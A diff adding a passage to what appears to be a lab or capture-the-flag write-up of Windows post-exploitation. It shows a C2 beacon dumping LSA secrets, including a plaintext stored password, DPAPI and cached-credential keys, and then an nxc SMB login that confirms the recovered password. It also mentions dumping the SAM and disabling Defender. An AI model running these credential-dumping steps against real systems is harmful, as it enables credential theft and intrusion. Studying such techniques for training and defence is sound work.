@@ -496,7 +496,56 @@ And now i can just dump the SAM
 
 I can also disable defender if i want!
 
+```python
++--- Task [fc7f666c] closed ----------------------------------------------------------+
 
+[27/12 20:20:01] ethan [b7406dfc] beacon > lsadump_secrets
+[27/12 20:20:01] [*] BOF: lsadump::secrets
+[27/12 20:20:01] [*] Agent called server, sent [10.03 Kb]
+[27/12 20:20:01] [+] BOF output
+
+Local name : WINSERVER01
+SysKey : e7083307e93d372584854070f734ae21
+Domain     : WINSERVER01
+Domain name: WORKGROUP
+
+Policy subsystem is : 1.18
+LSA Key(s) : 1, default {ee50aed9-3216-c385-2a46-4f5475008629}
+  [00] {ee50aed9-3216-c385-2a46-4f5475008629} 272b11cf14690b909534de9309ccd1aa7bbdab0d671ac13e7e150331b4eb0d35
+
+Secret  : DefaultPassword
+
+cur/text: D2RE6xBc2pBO
+
+Secret  : DPAPI_SYSTEM
+
+cur/hex : 010000007449717a610f1c7789a0877213aeab37833c647bdc28234342ad106e071b390a92cf9dd573f15f3f
+    full: 7449717a610f1c7789a0877213aeab37833c647bdc28234342ad106e071b390a92cf9dd573f15f3f
+    m/u : 7449717a610f1c7789a0877213aeab37833c647b / dc28234342ad106e071b390a92cf9dd573f15f3f
+old/hex : 010000002f2c66e912b9647796dc00425ea0badec3e52b464558c409359d536bdd011554dbebd2b53d3cb7f5
+    full: 2f2c66e912b9647796dc00425ea0badec3e52b464558c409359d536bdd011554dbebd2b53d3cb7f5
+    m/u : 2f2c66e912b9647796dc00425ea0badec3e52b46 / 4558c409359d536bdd011554dbebd2b53d3cb7f5
+
+Secret  : NL$KM
+
+cur/hex : b696c77e178a0cdd8c39c20aa2912444a2e44dc2095946c07f95ea11cb7fcb72ec2e5a06011b26fe6da7880fa5e71fa596cde53fa0065ec1a501a1ce8c247695
+    (Cached domain credentials key)
+old/hex : b696c77e178a0cdd8c39c20aa2912444a2e44dc2095946c07f95ea11cb7fcb72ec2e5a06011b26fe6da7880fa5e71fa596cde53fa0065ec1a501a1ce8c247695
+    (Cached domain credentials key)
+[27/12 20:20:01] [+] BOF finished
+
++--- Task [b7406dfc] closed ----------------------------------------------------------+
+```
+
+I can also get the password for `alfonso`
+
+```python
+❯❯❯ nxc smb winserver01.hs -u 'alfonso' -p 'D2RE6xBc2pBO'      
+SMB         10.1.28.11      445    WINSERVER01      [*] Windows Server 2022 Build 20348 x64 (name:WINSERVER01) (domain:Winserver01) (signing:False) (SMBv1:False)
+SMB         10.1.28.11      445    WINSERVER01      [+] Winserver01\alfonso:D2RE6xBc2pBO 
+```
+
+As seen here the stored cred
 
 
 
